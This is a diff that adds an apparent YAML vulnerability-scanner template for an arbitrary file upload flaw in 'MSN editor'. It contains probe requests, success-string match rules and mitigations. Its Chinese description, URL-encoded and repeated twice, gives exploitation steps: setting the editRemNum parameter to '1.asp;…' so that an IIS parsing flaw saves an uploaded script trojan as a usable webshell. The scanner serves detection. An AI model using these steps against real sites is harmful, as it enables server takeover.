@@ -1,0 +1,110 @@
+Id:
+VulnIde: 'vuln-Tss-20109'
+Name: 'MSN编辑器任意文件上传漏洞'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: GET
+    Url: '/admin/uploadPic.asp?language=&editImageNum=0&editRemNum='
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: '语料中的漏洞链接（已归一化为路径）'
+  - Method: GET
+    Url: '/news/uppic/41513102009204012_1.gif'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: '语料中的漏洞链接（已归一化为路径）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      upload success
+      上传成功
+      save path
+      文件上传成功
+      shell.jpg
+      /scripts/
+TestDepth: single-domain
+Verification: unverified
+Confidence: 50
+Author: TestSecScan
+CweId: 'CWE-434'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】MSN编辑器任意文件上传漏洞
+  
+  【复现要点（语料节选）】
+  %3Ch1%3E# Msn editor%3C/h1%3E
+  %3Ch3%3E利用WIN 2003 IIS文件名称解析漏洞获得SHELL%3C/h3%3E
+  %3Cp%3E影响版本：未知%3Cbr%3E
+  脆弱描述：%3Cbr%3E
+  点击图片上传后会出现上传页面，地址为%3Cbr%3E
+  %3Ca href="http://navisec.it/admin/uploadPic.asp?language=&editImageNum=0&editRemNum="%3Ehttp://navisec.it/admin/uploadPic.asp?language=&editImageNum=0&editRemNum=%3C/a%3E%3Cbr%3E
+  用普通的图片上传后，地址为%3Cbr%3E
+  %3Ca href="http://navisec.it/news/uppic/41513102009204012_1.gif"%3Ehttp://navisec.it/news/uppic/41513102009204012_1.gif%3C/a%3E%3Cbr%3E
+  记住这时候的路径，再点击图片的上传，这时候地址就变成了%3Cbr%3E
+  %3Ca href="http://navisec.it/news/admin/uploadPic.asp?language=&editImageNum=1&editRemNum=41513102009204012"%3Ehttp://navisec.it/news/admin/uploadPic.asp?language=&editImageNum=1&editRemNum=41513102009204012%3C/a%3E%3Cbr%3E
+  很明显。图片的地址是根据RemNum后面的编号生成的。%3Cbr%3E
+  攻击利用:%3Cbr%3E
+  配合IIS的解析漏洞，把RemNum后面的数据修改为1.asp;41513102009204012，变成下面这个地址%3Cbr%3E
+  %3Ca href="http://navisec.it/admin/uploadPic.asp?language=&editImageNum=0&editRemNum=1.asp;41513102009204012"%3Ehttp://navisec.it/admin/uploadPic.asp?language=&editImageNum=0&editRemNum=1.asp;41513102009204012%3C/a%3E%3Cbr%3E
+  然后在浏览器里打开，然后选择你的脚本木马上传，将会返回下面的地址%3Cbr%3E
+  uppic/1.asp;41513102009204012_2.gif%3Cbr%3E
+  直接打开就是我们的小马地址！%3C/p%3E
+  
+  【判定依据】上传请求返回成功特征即判定（后续需人工确认落盘路径）。
+  【语料来源】xsssql（xsssql/aid-64605）
+Solution: |-
+  上传文件重命名并隔离存储，校验类型/内容白名单，上传目录禁止执行权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=164605
+  https://github.com/BaizeSec/bylibrary/tree/main/docs
+  http://navisec.it/news/uppic/41513102009204012_1.gif
+PocType: yaml
+PocNum: 2
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: MSN编辑器任意文件上传漏洞
+    Description: |
+      【语料描述】MSN编辑器任意文件上传漏洞
+      
+      【复现要点（语料节选）】
+      %3Ch1%3E# Msn editor%3C/h1%3E
+      %3Ch3%3E利用WIN 2003 IIS文件名称解析漏洞获得SHELL%3C/h3%3E
+      %3Cp%3E影响版本：未知%3Cbr%3E
+      脆弱描述：%3Cbr%3E
+      点击图片上传后会出现上传页面，地址为%3Cbr%3E
+      %3Ca href="http://navisec.it/admin/uploadPic.asp?language=&editImageNum=0&editRemNum="%3Ehttp://navisec.it/admin/uploadPic.asp?language=&editImageNum=0&editRemNum=%3C/a%3E%3Cbr%3E
+      用普通的图片上传后，地址为%3Cbr%3E
+      %3Ca href="http://navisec.it/news/uppic/41513102009204012_1.gif"%3Ehttp://navisec.it/news/uppic/41513102009204012_1.gif%3C/a%3E%3Cbr%3E
+      记住这时候的路径，再点击图片的上传，这时候地址就变成了%3Cbr%3E
+      %3Ca href="http://navisec.it/news/admin/uploadPic.asp?language=&editImageNum=1&editRemNum=41513102009204012"%3Ehttp://navisec.it/news/admin/uploadPic.asp?language=&editImageNum=1&editRemNum=41513102009204012%3C/a%3E%3Cbr%3E
+      很明显。图片的地址是根据RemNum后面的编号生成的。%3Cbr%3E
+      攻击利用:%3Cbr%3E
+      配合IIS的解析漏洞，把RemNum后面的数据修改为1.asp;41513102009204012，变成下面这个地址%3Cbr%3E
+      %3Ca href="http://navisec.it/admin/uploadPic.asp?language=&editImageNum=0&editRemNum=1.asp;41513102009204012"%3Ehttp://navisec.it/admin/uploadPic.asp?language=&editImageNum=0&editRemNum=1.asp;41513102009204012%3C/a%3E%3Cbr%3E
+      然后在浏览器里打开，然后选择你的脚本木马上传，将会返回下面的地址%3Cbr%3E
+      uppic/1.asp;41513102009204012_2.gif%3Cbr%3E
+      直接打开就是我们的小马地址！%3C/p%3E
+      
+      【判定依据】上传请求返回成功特征即判定（后续需人工确认落盘路径）。
+      【语料来源】xsssql（xsssql/aid-64605）
+    Solution: |
+      上传文件重命名并隔离存储，校验类型/内容白名单，上传目录禁止执行权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Arbitrary File Upload (xsssql aid-64605)
+    Description: |
+      [Corpus] Arbitrary File Upload in the component described by the article (aid-64605). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Rename and isolate uploaded files, validate type/content against an allowlist, and disable execution on upload directories.
+    AffectedProducts: ""
